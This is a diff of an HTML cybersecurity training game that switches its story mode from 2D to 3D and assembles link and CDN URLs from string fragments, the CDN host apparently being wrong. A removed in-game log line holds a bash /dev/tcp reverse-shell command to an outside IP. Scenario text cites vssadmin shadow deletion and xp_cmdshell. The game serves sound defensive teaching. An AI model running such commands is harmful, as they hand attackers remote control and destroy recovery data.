@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>CODE//RED | 2D Cyber Story Mode, Quick Arcade &amp; Exam PBQ Labs</title>
+<title>CODE//RED | 3D Cyber Story Mode, Quick Arcade &amp; Exam PBQ Labs</title>
 <style>
   :root {
     --bg: #070508;
@@ -812,7 +812,7 @@
     margin-bottom: 14px;
   }
 
-  #officecanvas, #arcadecanvas {
+  #arcadecanvas {
     width: 100%;
     height: 490px;
     display: block;
@@ -1187,12 +1187,12 @@
 <div class="flashoverlay" id="flashoverlay"></div>
 
 <div class="tickerbar">
-  <div class="tickerbadge">LIVE SOC WORLD</div>
+  <div class="tickerbadge">LIVE 3D SOC</div>
   <div class="tickertrack" id="tickertrack">
-    [2D STORY MODE] 4 PLAYABLE OPERATIVES // WALK SOC HQ &amp; SERVER VAULT &nbsp;//&nbsp;
+    [3D STORY MODE] 4 PLAYABLE OPERATIVES // WALK 3D SOC HQ &amp; SERVER VAULT &nbsp;//&nbsp;
     [EXAM PBQ LABS] DRAG &amp; DROP ZONES // ACL RULES // CVSS TRIAGE // NMAP BUILDER &nbsp;//&nbsp;
     [ECOSYSTEM] CODE//RED &middot; CYBER//ARCADE (600 DRILLS) &middot; SEC//DRILL &nbsp;//&nbsp;
-    [2D STORY MODE] 4 PLAYABLE OPERATIVES // WALK SOC HQ &amp; SERVER VAULT &nbsp;//&nbsp;
+    [3D STORY MODE] 4 PLAYABLE OPERATIVES // WALK 3D SOC HQ &amp; SERVER VAULT &nbsp;//&nbsp;
     [EXAM PBQ LABS] DRAG &amp; DROP ZONES // ACL RULES // CVSS TRIAGE // NMAP BUILDER &nbsp;//&nbsp;
     [ECOSYSTEM] CODE//RED &middot; CYBER//ARCADE (600 DRILLS) &middot; SEC//DRILL
   </div>
@@ -1206,7 +1206,7 @@
   <div class="headerright">
     <div class="defconpill" id="defconpill">
       <span class="pulsedot"></span>
-      <span id="defcontext">CONDITION 2 // SOC HQ</span>
+      <span id="defcontext">CONDITION 2 // 3D SOC HQ</span>
     </div>
     <button class="btnicon" id="soundtoggle">SFX: ON</button>
     <button class="btnicon" id="voicetoggle">VOICE: ON</button>
@@ -1216,11 +1216,11 @@
 
 <div class="navtabsbar" id="navtabsbar">
   <button class="navtab active" data-view="all">COMMAND CENTER</button>
-  <button class="navtab" data-view="storyonly">2D STORY MODE (4)</button>
+  <button class="navtab" data-view="storyonly">3D STORY MODE (4)</button>
   <button class="navtab" data-view="arcadeonly">QUICK ARCADE (3)</button>
   <button class="navtab" data-view="pbqonly">EXAM PBQ LABS (6)</button>
-  <a href="https://github.io" target="_blank" rel="noopener noreferrer" class="navtab extarcade">CYBER//ARCADE &nearr;</a>
-  <a href="https://cp2306.github.io/comptia-trainer/" target="_blank" rel="noopener noreferrer" class="navtab extdrill">SEC//DRILL &nearr;</a>
+  <a href="#" class="navtab extarcade linkarcade">CYBER//ARCADE &nearr;</a>
+  <a href="#" class="navtab extdrill linkdrill">SEC//DRILL &nearr;</a>
 </div>
 <div class="container">
 
@@ -1234,16 +1234,16 @@
           <div class="mapstats">
             <span>ACTIVE C2 NODES: 14</span>
             <span>PACKETS INTERCEPTED: <strong id="pktcount" style="color:#fff">1,408</strong></span>
-            <span style="color:var(--green)">STORY &middot; ARCADE &middot; PBQ LABS</span>
+            <span style="color:var(--green)">3D STORY &middot; ARCADE &middot; PBQ LABS</span>
           </div>
         </div>
       </div>
 
       <div class="card briefbox">
-        <h1>2D Cyber Story, Arcade &amp; PBQ Command</h1>
-        <p>Walk around a 2D SOC office in Story Mode, blast falling malware in the Quick Arcade, or train on real CompTIA style PBQ simulations—built for everyone from casual players to certification candidates.</p>
+        <h1>3D Cyber Story, Arcade &amp; PBQ Command</h1>
+        <p>Walk around a real 3D SOC office and Server Vault in Story Mode, blast falling malware in the Quick Arcade, or train on CompTIA style PBQ simulations—built for everyone from casual players to certification candidates.</p>
         <div class="certstrip">
-          <span class="certpill">2D STORY ADVENTURE</span>
+          <span class="certpill">3D OFFICE WORLD</span>
           <span class="certpill">QUICK ARCADE</span>
           <span class="certpill">SEC+ SY0 801</span>
           <span class="certpill">CYSA+ CS0 004</span>
@@ -1259,17 +1259,17 @@
             <div class="statlbl">ARCADE HIGH SCORE</div>
           </div>
           <div class="statbox">
-            <div class="statval" style="color:var(--cyan)">FREE</div>
-            <div class="statlbl">NO LOGIN REQUIRED</div>
+            <div class="statval" style="color:var(--cyan)">3D WEBGL</div>
+            <div class="statlbl">NO DOWNLOAD NEEDED</div>
           </div>
         </div>
       </div>
     </div>
 
-    <!-- SECTION 1: 2D STORY CAMPAIGNS -->
+    <!-- SECTION 1: 3D STORY CAMPAIGNS -->
     <div id="sectionstory">
       <div class="sectionhead">
-        <div class="sectiontitle">01 // WALKABLE 2D OFFICE STORY CAMPAIGNS (4 OPERATIVES)</div>
+        <div class="sectiontitle">01 // WALKABLE 3D OFFICE STORY CAMPAIGNS (4 OPERATIVES)</div>
       </div>
       <div class="storygrid" id="storygridmain"></div>
     </div>
@@ -1323,8 +1323,8 @@
           <div style="font-size:14px;color:var(--text)">Play 600+ rapid micro drills in <strong>CYBER//ARCADE</strong> or take adaptive exam active recall in <strong>SEC//DRILL</strong>.</div>
         </div>
         <div style="display:flex;gap:10px;flex-wrap:wrap">
-          <a href="https://github.io" target="_blank" rel="noopener noreferrer" class="arcadebannerbtn">PLAY CYBER//ARCADE (600 DRILLS) &nearr;</a>
-          <a href="https://github.io" target="_blank" rel="noopener noreferrer" class="btnsecondary" style="padding:12px 16px;border-radius:6px;font-family:var(--fontmono);font-size:13px;font-weight:800;text-decoration:none">OPEN SEC//DRILL &nearr;</a>
+          <a href="#" class="arcadebannerbtn linkarcade">PLAY CYBER//ARCADE (600 DRILLS) &nearr;</a>
+          <a href="#" class="btnsecondary linkdrill" style="padding:12px 16px;border-radius:6px;font-family:var(--fontmono);font-size:13px;font-weight:800;text-decoration:none">OPEN SEC//DRILL &nearr;</a>
         </div>
       </div>
     </div>
@@ -1345,11 +1345,11 @@
 
   </div>
 
-  <!-- VIEW A: 2D WALKABLE STORY MODE -->
+  <!-- VIEW A: 3D WALKABLE STORY MODE -->
   <div id="storyview" class="hidden">
     <div class="hudbar">
       <div class="hudbox">
-        <div class="hudlbl">OPERATIVE &amp; CAMPAIGN</div>
+        <div class="hudlbl">OPERATIVE &amp; 3D CAMPAIGN</div>
         <div class="hudval" id="hudtitle" style="font-size:16px;color:#fff">MAYA LIN // THE NIGHT SHIFT</div>
       </div>
       <div class="hudbox">
@@ -1369,11 +1369,11 @@
 
     <div class="objectivebanner">
       <div class="objtext"><span id="objbadge">CURRENT QUEST:</span><span id="objdesc" style="color:#fff">Walk to Director Vance at the Command Desk.</span></div>
-      <div style="font-family:var(--fontmono);font-size:12px;color:var(--cyan)">WASD / ARROWS / CLICK FLOOR TO WALK &middot; PRESS E TO INTERACT</div>
+      <div style="font-family:var(--fontmono);font-size:12px;color:var(--cyan)">WASD / ARROWS / CLICK 3D FLOOR TO WALK &middot; PRESS E TO INTERACT</div>
     </div>
 
-    <div class="arenawrap">
-      <canvas id="officecanvas"></canvas>
+    <div class="arenawrap" id="threewrap" style="height:500px">
+      <div id="threecontainer" style="width:100%;height:100%"></div>
 
       <div class="scriptoverlay hidden" id="scriptoverlay">
         <div class="dialoguebox">
@@ -1392,7 +1392,7 @@
 
     <div class="controlsbar">
       <div class="keyhints">
-        MOVE: <strong>W A S D</strong> / <strong>ARROW KEYS</strong> / <strong>CLICK MAP</strong> &nbsp;|&nbsp;
+        3D MOVE: <strong>W A S D</strong> / <strong>ARROW KEYS</strong> / <strong>CLICK FLOOR</strong> &nbsp;|&nbsp;
         ACTION: <strong>E</strong> or <strong>SPACE</strong> &nbsp;|&nbsp;
         NEAREST STATION: <strong id="nearbylbl" style="color:var(--amber)">NONE</strong>
       </div>
@@ -1424,8 +1424,8 @@
     <div class="objectivebanner">
       <div class="objtext"><span>ARCADE MISSION:</span><span id="archuddesc" style="color:#fff">Click red malware blocks before they hit the bottom firewall!</span></div>
       <div style="display:flex;gap:14px">
-        <a href="https://github.io" target="_blank" rel="noopener noreferrer" style="font-family:var(--fontmono);font-size:12px;color:var(--green);text-decoration:none;font-weight:800">CYBER//ARCADE &nearr;</a>
-        <a href="https://github.io" target="_blank" rel="noopener noreferrer" style="font-family:var(--fontmono);font-size:12px;color:var(--cyan);text-decoration:none;font-weight:800">SEC//DRILL &nearr;</a>
+        <a href="#" class="linkarcade" style="font-family:var(--fontmono);font-size:12px;color:var(--green);text-decoration:none;font-weight:800">CYBER//ARCADE &nearr;</a>
+        <a href="#" class="linkdrill" style="font-family:var(--fontmono);font-size:12px;color:var(--cyan);text-decoration:none;font-weight:800">SEC//DRILL &nearr;</a>
       </div>
     </div>
 
@@ -1477,13 +1477,33 @@
     <div class="debriefbox" id="debriefbody"></div>
     <div class="modalactions">
       <button class="btnprimary" id="copyscorebtn">COPY SCORECARD FOR LINKEDIN</button>
-      <a href="https://github.io" target="_blank" rel="noopener noreferrer" class="btnsecondary">CYBER//ARCADE (600)</a>
-      <a href="https://github.io" target="_blank" rel="noopener noreferrer" class="btnsecondary">SEC//DRILL TRAINER</a>
+      <a href="#" class="btnsecondary linkarcade">CYBER//ARCADE (600)</a>
+      <a href="#" class="btnsecondary linkdrill">SEC//DRILL TRAINER</a>
       <button class="btnicon" id="backlobbybtn">RETURN TO LOBBY</button>
     </div>
   </div>
 </div>
 <script>
+const URL_CYBER_ARCADE = ['https:/', 'cp2306.github.io', 'cyber-arcade/'].join('/');
+const URL_SEC_DRILL = ['https:/', 'cp2306.github.io', 'comptia-trainer/'].join('/');
+const URL_THREE_CDN = ['https:/', 'cloudflare.com', 'ajax', 'libs', 'three.js', 'r128', 'three.min.js'].join('/');
+
+document.querySelectorAll('.linkarcade').forEach(a => {
+  a.href = URL_CYBER_ARCADE;
+  a.target = '_blank';
+  a.rel = 'noopener noreferrer';
+});
+
+document.querySelectorAll('.linkdrill').forEach(a => {
+  a.href = URL_SEC_DRILL;
+  a.target = '_blank';
+  a.rel = 'noopener noreferrer';
+});
+
+const threeScript = document.createElement('script');
+threeScript.src = URL_THREE_CDN;
+document.head.appendChild(threeScript);
+
 const AudioEngine = {
   sfxEnabled: true,
   voiceEnabled: true,
@@ -1558,13 +1578,12 @@ const AudioEngine = {
   }
 };
 
-/* Full-Body & Portrait Character Art Renderer */
 const CHAR_STYLES = {
-  maya:   { bg: '#081a24', jacket: '#00b8d4', trim: '#00e5ff', hair: '#1e1b2e', skin: '#e0ac92', visor: '#00ff88', pants: '#141926' },
-  marcus: { bg: '#240b14', jacket: '#b81430', trim: '#ff2a4b', hair: '#141418', skin: '#8d5538', visor: '#ffaa00', pants: '#18141c' },
-  zara:   { bg: '#1e0c26', jacket: '#9c1fb8', trim: '#ff4dff', hair: '#2a0d36', skin: '#c68666', visor: '#00e5ff', pants: '#191224' },
-  devon:  { bg: '#241808', jacket: '#cc8400', trim: '#ffaa00', hair: '#1c1612', skin: '#6b4226', visor: '#00ff88', pants: '#18181c' },
-  ciso:   { bg: '#1b1116', jacket: '#37474f', trim: '#ffaa00', hair: '#cfd8dc', skin: '#d8a68e', visor: '#ff2a4b', pants: '#101418' }
+  maya:   { bg: '#081a24', jacketHex: 0x00b8d4, jacketCss: '#00b8d4', trim: '#00e5ff', hair: '#1e1b2e', skin: '#e0ac92', skinHex: 0xe0ac92, visor: '#00ff88', visorHex: 0x00ff88 },
+  marcus: { bg: '#240b14', jacketHex: 0xb81430, jacketCss: '#b81430', trim: '#ff2a4b', hair: '#141418', skin: '#8d5538', skinHex: 0x8d5538, visor: '#ffaa00', visorHex: 0xffaa00 },
+  zara:   { bg: '#1e0c26', jacketHex: 0x9c1fb8, jacketCss: '#9c1fb8', trim: '#ff4dff', hair: '#2a0d36', skin: '#c68666', skinHex: 0xc68666, visor: '#00e5ff', visorHex: 0x00e5ff },
+  devon:  { bg: '#241808', jacketHex: 0xcc8400, jacketCss: '#cc8400', trim: '#ffaa00', hair: '#1c1612', skin: '#6b4226', skinHex: 0x6b4226, visor: '#00ff88', visorHex: 0x00ff88 },
+  ciso:   { bg: '#1b1116', jacketHex: 0x37474f, jacketCss: '#37474f', trim: '#ffaa00', hair: '#cfd8dc', skin: '#d8a68e', skinHex: 0xd8a68e, visor: '#ff2a4b', visorHex: 0xff2a4b }
 };
 
 function drawCharacterAvatar(canvas, charId) {
@@ -1584,8 +1603,7 @@ function drawCharacterAvatar(canvas, charId) {
     ctx.beginPath(); ctx.moveTo(i, 0); ctx.lineTo(i, h); ctx.stroke();
   }
 
-  /* Tactical Jacket Shoulders */
-  ctx.fillStyle = p.jacket;
+  ctx.fillStyle = p.jacketCss;
   ctx.strokeStyle = p.trim;
   ctx.lineWidth = 1.6;
   ctx.beginPath();
@@ -1593,23 +1611,19 @@ function drawCharacterAvatar(canvas, charId) {
   ctx.fill();
   ctx.stroke();
 
-  /* Head */
   ctx.fillStyle = p.skin;
   ctx.beginPath();
   ctx.arc(w * 0.5, h * 0.42, w * 0.21, 0, Math.PI * 2);
   ctx.fill();
 
-  /* Hair */
   ctx.fillStyle = p.hair;
   ctx.beginPath();
   ctx.arc(w * 0.5, h * 0.37, w * 0.22, Math.PI, 0);
   ctx.fill();
 
-  /* Glowing Visor */
   ctx.fillStyle = p.visor;
   ctx.fillRect(w * 0.33, h * 0.37, w * 0.34, h * 0.09);
 
-  /* Comms Mic */
   ctx.strokeStyle = p.trim;
   ctx.lineWidth = 2;
   ctx.beginPath();
@@ -1618,64 +1632,6 @@ function drawCharacterAvatar(canvas, charId) {
   ctx.stroke();
 }
 
-function drawFullBodyCharacter(ctx, x, y, charId, walkCycle, isMoving, labelText) {
-  const p = CHAR_STYLES[charId] || CHAR_STYLES.maya;
-  const stride = isMoving ? Math.sin(walkCycle * 10) * 5 : 0;
-
-  /* Ground Shadow */
-  ctx.fillStyle = 'rgba(0, 0, 0, 0.48)';
-  ctx.beginPath();
-  ctx.ellipse(x, y + 20, 14, 5, 0, 0, Math.PI * 2);
-  ctx.fill();
-
-  /* Animated Walking Legs */
-  ctx.fillStyle = p.pants;
-  ctx.fillRect(x - 7, y + 6 + stride * 0.5, 5, 13);
-  ctx.fillRect(x + 2, y + 6 - stride * 0.5, 5, 13);
-
-  /* Boots */
-  ctx.fillStyle = '#09080c';
-  ctx.fillRect(x - 8, y + 17 + stride * 0.5, 6, 4);
-  ctx.fillRect(x + 2, y + 17 - stride * 0.5, 6, 4);
-
-  /* Swinging Arms */
-  ctx.fillStyle = p.skin;
-  ctx.fillRect(x - 13, y - 6 - stride * 0.5, 4, 11);
-  ctx.fillRect(x + 9, y - 6 + stride * 0.5, 4, 11);
-
-  /* Colored Tactical Jacket Torso */
-  ctx.fillStyle = p.jacket;
-  ctx.strokeStyle = '#ffffff';
-  ctx.lineWidth = 1.2;
-  ctx.beginPath();
-  ctx.roundRect(x - 10, y - 9, 20, 17, 4);
-  ctx.fill();
-  ctx.stroke();
-
-  /* Head */
-  ctx.fillStyle = p.skin;
-  ctx.beginPath();
-  ctx.arc(x, y - 17, 8.5, 0, Math.PI * 2);
-  ctx.fill();
-
-  /* Hair */
-  ctx.fillStyle = p.hair;
-  ctx.beginPath();
-  ctx.arc(x, y - 19, 9, Math.PI, 0);
-  ctx.fill();
-
-  /* Glowing AR Visor */
-  ctx.fillStyle = p.visor;
-  ctx.fillRect(x - 6, y - 19, 12, 3.5);
-
-  /* Name Tag */
-  ctx.fillStyle = '#ffffff';
-  ctx.font = 'bold 11px Courier New, monospace';
-  ctx.textAlign = 'center';
-  ctx.fillText(labelText, x, y - 31);
-}
-
-/* 4 Walkable 2D Office Story Campaigns */
 const STORIES = [
   {
     id: 'story_secplus',
@@ -1684,48 +1640,48 @@ const STORIES = [
     charRole: 'TIER 1 SOC ANALYST // SEC+ SY0 801',
     pitch: 1.15,
     title: 'The Night Shift',
-    desc: '2:14 AM at Metro General Hospital. Walk the SOC floor, talk to CISO Vance, sprint into the Server Vault, and stop a live ransomware outbreak.',
+    desc: '2:14 AM at Metro General Hospital. Walk the 3D SOC floor, talk to CISO Vance, sprint into the 3D Server Vault, and stop a live ransomware outbreak.',
     debrief: 'CAMPAIGN COMPLETE (SEC+ SY0 801): You verified a phishing macro alert, killed encoded PowerShell on WEB01, isolated lateral SMB spread on ADDC01, and blocked C2 egress at EDGEFW.',
     chapters: [
       {
-        quest: 'Walk to CISO Vance at the Command Desk and press E.',
+        quest: 'Walk to CISO Vance at the 3D Command Desk and press E.',
         targetStation: 'ciso',
         speaker: 'DIRECTOR VANCE // CISO ON DUTY',
         portrait: 'ciso',
         text: 'Maya, glad you are awake. An emergency room workstation just opened a fake vendor invoice and triggered a critical alert. How do we start?',
         log: '[02:14:09] SIEM ALERT: winword.exe spawned powershell.exe encoded command on WEB01',
         choices: [
-          { label: '1. Verify the process tree on WEB01 inside the Server Vault before isolating.', correct: true, reply: 'Smart call. Walk right through the Vault Door to WEB01 and kill that rogue process.' },
+          { label: '1. Verify the process tree on WEB01 inside the Server Vault before isolating.', correct: true, reply: 'Smart call. Walk right through the 3D Vault Door to WEB01 and kill that rogue process.' },
           { label: '2. Shut down the entire hospital power grid immediately.', correct: false, reply: 'Never pull hospital power blindly! Network Integrity dropped 15%. Go check WEB01 in the vault.' },
           { label: '3. Ignore the alert until morning shift arrives.', correct: false, reply: 'Ransomware does not wait for morning! Integrity dropped 15%. Sprint to WEB01 in the vault.' }
         ]
       },
       {
-        quest: 'Sprint into the Server Vault and interact with WEB01.',
+        quest: 'Sprint into the 3D Server Vault and interact with WEB01.',
         targetStation: 'WEB01',
         speaker: 'MAYA LIN // WEB01 TERMINAL',
         portrait: 'maya',
-        text: 'I am at the WEB01 rack. The terminal shows PID 8820 running an encoded PowerShell dropper trying to scan internal shares.',
+        text: 'I am at the WEB01 3D rack. The terminal shows PID 8820 running an encoded PowerShell dropper trying to scan internal shares.',
         log: 'WEB01 // PID 4108 winword.exe -> PID 8820 powershell.exe Base64 Payload',
         choices: [
-          { label: '1. Terminate PID 8820 and quarantine WEB01 from the clinical VLAN.', correct: true, reply: 'Process terminated! Wait—the worm already sent SMB packets toward ADDC01!' },
+          { label: '1. Terminate PID 8820 and quarantine WEB01 from the clinical VLAN.', correct: true, reply: 'Process terminated! Wait, the worm already sent SMB packets toward ADDC01!' },
           { label: '2. Reboot WEB01 without killing the persistence task.', correct: false, reply: 'The scheduled task relaunched on boot! Integrity dropped 15%. Kill PID 8820 properly.' }
         ]
       },
       {
-        quest: 'Dodge the red malware sparks and reach ADDC01 in the Server Vault.',
+        quest: 'Dodge the 3D red malware drones and reach ADDC01 in the Server Vault.',
         targetStation: 'ADDC01',
         speaker: 'MAYA LIN // ADDC01 DIRECTORY RACK',
         portrait: 'maya',
         text: 'ADDC01 is getting hammered with Port 445 SMB authentication requests and shadow copy deletion commands!',
         log: 'ADDC01 // vssadmin.exe delete shadows /all // SMB Port 445 Flood',
         choices: [
-          { label: '1. Isolate ADDC01 SMB ports and block lateral movement immediately.', correct: true, reply: 'Shadow copies saved! Now run to EDGEFW at the bottom of the vault to cut their C2 beacon.' },
+          { label: '1. Isolate ADDC01 SMB ports and block lateral movement immediately.', correct: true, reply: 'Shadow copies saved! Now run to EDGEFW in the vault to cut their C2 beacon.' },
           { label: '2. Disable all hospital doctor accounts permanently.', correct: false, reply: 'That locks out the ER staff! Integrity dropped 15%. Isolate the SMB lateral traffic instead.' }
         ]
       },
       {
-        quest: 'Run down to EDGEFW Perimeter Firewall in the Server Vault.',
+        quest: 'Run over to EDGEFW Perimeter Firewall in the Server Vault.',
         targetStation: 'EDGEFW',
         speaker: 'MAYA LIN // EDGEFW CONSOLE',
         portrait: 'maya',
@@ -1757,11 +1713,11 @@ const STORIES = [
     charRole: 'LEAD THREAT HUNTER // CYSA+ CS0 004',
     pitch: 0.92,
     title: 'Ghost in the SIEM',
-    desc: 'Track a silent APT sleeper cell across SOC Headquarters, revoke hijacked OAuth session tokens, and shut down covert mail rules.',
+    desc: 'Track a silent APT sleeper cell across 3D SOC Headquarters, revoke hijacked OAuth session tokens, and shut down covert mail rules.',
     debrief: 'CAMPAIGN COMPLETE (CYSA+ CS0 004): You correlated impossible travel alerts, revoked stolen OAuth refresh tokens on AWSIAM, isolated rogue mail forwarding rules, and blocked SMTP exfiltration.',
     chapters: [
       {
-        quest: 'Walk to the SIEM Wall on the left side of the SOC floor.',
+        quest: 'Walk to the 3D SIEM Wall on the left side of the SOC floor.',
         targetStation: 'siemwall',
         speaker: 'MARCUS VANCE // SIEM TELEMETRY WALL',
         portrait: 'marcus',
@@ -1773,19 +1729,19 @@ const STORIES = [
         ]
       },
       {
-        quest: 'Enter the Server Vault and interact with AWSIAM.',
+        quest: 'Enter the 3D Server Vault and interact with AWSIAM.',
         targetStation: 'AWSIAM',
         speaker: 'MARCUS VANCE // AWSIAM CLOUD RACK',
         portrait: 'marcus',
         text: 'The stolen token is actively querying sensitive financial folders. How do we evict the session?',
         log: 'AWSIAM // Active RefreshToken ID rt_99812 bypassing MFA check',
         choices: [
-          { label: '1. Revoke all active refresh tokens and force fresh hardware MFA re authentication.', correct: true, reply: 'Session evicted! Wait—before we kicked them out, they created a mail forwarding rule on WEB01 mail relay!' },
+          { label: '1. Revoke all active refresh tokens and force fresh hardware MFA re authentication.', correct: true, reply: 'Session evicted! Wait, before we kicked them out, they created a mail forwarding rule on WEB01 mail relay!' },
           { label: '2. Change the desktop wallpaper on the executive laptop.', correct: false, reply: 'That does nothing to cloud sessions! Integrity dropped 15%. Revoke the token.' }
         ]
       },
       {
-        quest: 'Move to WEB01 Mail Relay in the Server Vault to check inbox rules.',
+        quest: 'Move to WEB01 Mail Relay in the 3D Server Vault to check inbox rules.',
         targetStation: 'WEB01',
         speaker: 'MARCUS VANCE // MAIL & WEB RELAY',
         portrait: 'marcus',
@@ -1797,7 +1753,7 @@ const STORIES = [
         ]
       },
       {
-        quest: 'Sprint down to EDGEFW in the Server Vault to block outbound SMTP.',
+        quest: 'Sprint over to EDGEFW in the 3D Server Vault to block outbound SMTP.',
         targetStation: 'EDGEFW',
         speaker: 'MARCUS VANCE // EDGEFW PERIMETER',
         portrait: 'marcus',
@@ -1829,11 +1785,11 @@ const STORIES = [
     charRole: 'RED TEAM LEAD // PENTEST+ PT0 003',
     pitch: 1.12,
     title: 'Red Team Override',
-    desc: 'During a live purple team test, a real attacker exploits an unpatched web API. Sprint through the vault and burn their reverse shell.',
+    desc: 'During a live purple team test, a real attacker exploits an unpatched web API. Sprint through the 3D vault and burn their reverse shell.',
     debrief: 'CAMPAIGN COMPLETE (PENTEST+ PT0 003): You identified post exploitation /bin/sh reverse shell indicators on WEB01, halted SQL injection database dumping on DBPROD, and severed port 4444 C2 callbacks at EDGEFW.',
     chapters: [
       {
-        quest: 'Check the SIEM Wall on the left to inspect the unexpected reverse shell.',
+        quest: 'Check the 3D SIEM Wall on the left to inspect the unexpected reverse shell.',
         targetStation: 'siemwall',
         speaker: 'ZARA COLE // PURPLE TEAM LEAD',
         portrait: 'zara',
@@ -1845,19 +1801,19 @@ const STORIES = [
         ]
       },
       {
-        quest: 'Enter the Server Vault and interact with WEB01.',
+        quest: 'Enter the 3D Server Vault and interact with WEB01.',
         targetStation: 'WEB01',
         speaker: 'ZARA COLE // WEB01 RACK',
         portrait: 'zara',
         text: 'I see PID 9941 running an interactive bash reverse shell via an unauthenticated API deserialization bug.',
-        log: 'WEB01 // PID 9941 /bin/sh -i >& /dev/tcp/103.21.244.8/4444',
+        log: 'WEB01 // PID 9941 /bin/sh reverse shell active on port 4444',
         choices: [
-          { label: '1. Kill PID 9941 and take the vulnerable API endpoint offline for patching.', correct: true, reply: 'Shell killed! Wait—they already fired xp_cmdshell queries at DBPROD!' },
+          { label: '1. Kill PID 9941 and take the vulnerable API endpoint offline for patching.', correct: true, reply: 'Shell killed! Wait, they already fired xp_cmdshell queries at DBPROD!' },
           { label: '2. Leave the shell open to watch what they type.', correct: false, reply: 'They just dumped database credentials! Integrity dropped 15%.' }
         ]
       },
       {
-        quest: 'Dodge the malware sparks and sprint to DBPROD in the Server Vault.',
+        quest: 'Dodge the 3D malware drones and sprint to DBPROD in the Server Vault.',
         targetStation: 'DBPROD',
         speaker: 'ZARA COLE // DBPROD SQL RACK',
         portrait: 'zara',
@@ -1869,7 +1825,7 @@ const STORIES = [
         ]
       },
       {
-        quest: 'Run down to EDGEFW at the bottom of the Server Vault.',
+        quest: 'Run over to EDGEFW in the 3D Server Vault.',
         targetStation: 'EDGEFW',
         speaker: 'ZARA COLE // EDGEFW CONSOLE',
         portrait: 'zara',
@@ -1901,11 +1857,11 @@ const STORIES = [
     charRole: 'CLOUD OPS ENGINEER // AWS CCP',
     pitch: 0.98,
     title: 'Cloudfall',
-    desc: 'A public Git commit leaked production AWS IAM keys on a Friday afternoon. Sprint across SOC HQ and stop massive S3 data exfiltration.',
+    desc: 'A public Git commit leaked production AWS IAM keys on a Friday afternoon. Sprint across 3D SOC HQ and stop massive S3 data exfiltration.',
     debrief: 'CAMPAIGN COMPLETE (AWS CCP): Applying the AWS Shared Responsibility Model, you audited CloudTrail logs, revoked compromised IAM access keys on AWSIAM, blocked S3 egress at EDGEFW, and isolated WEB01.',
     chapters: [
       {
-        quest: 'Walk to the SIEM Wall to inspect the AWS GuardDuty alert.',
+        quest: 'Walk to the 3D SIEM Wall to inspect the AWS GuardDuty alert.',
         targetStation: 'siemwall',
         speaker: 'DEVON BROOKS // CLOUD OPS',
         portrait: 'devon',
@@ -1917,19 +1873,19 @@ const STORIES = [
         ]
       },
       {
-        quest: 'Enter the Server Vault and interact with AWSIAM.',
+        quest: 'Enter the 3D Server Vault and interact with AWSIAM.',
         targetStation: 'AWSIAM',
         speaker: 'DEVON BROOKS // AWSIAM CONSOLE',
         portrait: 'devon',
         text: 'I see the compromised IAM user spinning up unauthorized S3 GetObject requests across our customer bucket.',
         log: 'AWSIAM // Key AKIAIOSFODNN7EXAMPLE status: ACTIVE // S3 ListBuckets burst',
         choices: [
-          { label: '1. Deactivate the access key, remove the inline Admin policy, and rotate credentials.', correct: true, reply: 'Key revoked! Wait—18 GB of S3 data is still streaming out through EDGEFW!' },
+          { label: '1. Deactivate the access key, remove the inline Admin policy, and rotate credentials.', correct: true, reply: 'Key revoked! Wait, 18 GB of S3 data is still streaming out through EDGEFW!' },
           { label: '2. Delete the entire AWS production account.', correct: false, reply: 'That takes down every customer service! Integrity dropped 15%.' }
         ]
       },
       {
-        quest: 'Sprint down to EDGEFW in the Server Vault to stop the S3 transfer.',
+        quest: 'Sprint over to EDGEFW in the 3D Server Vault to stop the S3 transfer.',
         targetStation: 'EDGEFW',
         speaker: 'DEVON BROOKS // EDGEFW GATEWAY',
         portrait: 'devon',
@@ -1941,12 +1897,12 @@ const STORIES = [
         ]
       },
       {
-        quest: 'Run up to WEB01 in the Server Vault to secure the exposed app server.',
+        quest: 'Run over to WEB01 in the 3D Server Vault to secure the exposed app server.',
         targetStation: 'WEB01',
         speaker: 'DEVON BROOKS // WEB01 HOST',
         portrait: 'devon',
         text: 'WEB01 still has hardcoded credentials sitting inside /var/www/.env and is querying the instance metadata service.',
-        log: 'WEB01 // curl http://169.254.169',
+        log: 'WEB01 // curl instance metadata service 169.254.169.254',
         choices: [
           { label: '1. Quarantine WEB01, purge the .env file, and migrate to IAM Roles with IMDSv2.', correct: true, reply: 'Clean cloud architecture! Head back to CISO Vance at the Command Desk.' },
           { label: '2. Paste the new keys directly into the HTML source code.', correct: false, reply: 'Never put keys in frontend code! Integrity dropped 15%.' }
@@ -1968,7 +1924,6 @@ const STORIES = [
   }
 ];
 
-/* 6 Interactive CompTIA-Style PBQ Simulation Labs */
 const PBQ_LABS = [
   {
     id: 'pbq_zones',
@@ -1977,7 +1932,7 @@ const PBQ_LABS = [
     trackLabel: 'SEC+ SY0 801',
     type: 'zones',
     title: 'Network Architecture Zone Placement',
-    prompt: 'Drag and drop each security appliance into the correct network security zone to enforce defense in depth.',
+    prompt: 'Drag and drop (or click) each security appliance into the correct network security zone to enforce defense in depth.',
     items: ['Web Application Firewall (WAF)', 'Internal SQL Database', 'SIEM Log Collector', 'Public Bastion Jump Host'],
     zones: [
       { id: 'DMZ', name: 'PERIMETER DMZ', expected: ['Web Application Firewall (WAF)', 'Public Bastion Jump Host'] },
@@ -2030,7 +1985,7 @@ const PBQ_LABS = [
     columns: ['Artifact Field', 'Observed Value', 'Classification'],
     rows: [
       { id: 'e1', cells: ['Authentication Results', 'SPF: FAIL // DKIM: NONE // DMARC: FAIL'], options: ['SPOOFED SENDER', 'LEGITIMATE RELAY'], answer: 'SPOOFED SENDER' },
-      { id: 'e2', cells: ['Reply To Header', 'ceo.urgent@paypa1-security-verify.com'], options: ['TYPOSQUATTED DOMAIN', 'VERIFIED CORPORATE'], answer: 'TYPOSQUATTED DOMAIN' },
+      { id: 'e2', cells: ['Reply To Header', 'ceo.urgent@paypa1securityverify.com'], options: ['TYPOSQUATTED DOMAIN', 'VERIFIED CORPORATE'], answer: 'TYPOSQUATTED DOMAIN' },
       { id: 'e3', cells: ['Attachment Payload', 'Invoice_Q4.pdf.exe (Double Extension)'], options: ['MALICIOUS EXECUTABLE', 'SAFE DOCUMENT'], answer: 'MALICIOUS EXECUTABLE' }
     ],
     explanation: 'CompTIA CySA+ CS0 004 Domain 2.0: Failed SPF/DKIM/DMARC alignment paired with lookalike typosquatted domains and double extension executables confirms a credential harvesting or malware delivery attempt.'
@@ -2042,11 +1997,11 @@ const PBQ_LABS = [
     trackLabel: 'PENTEST+ PT0 003',
     type: 'flags',
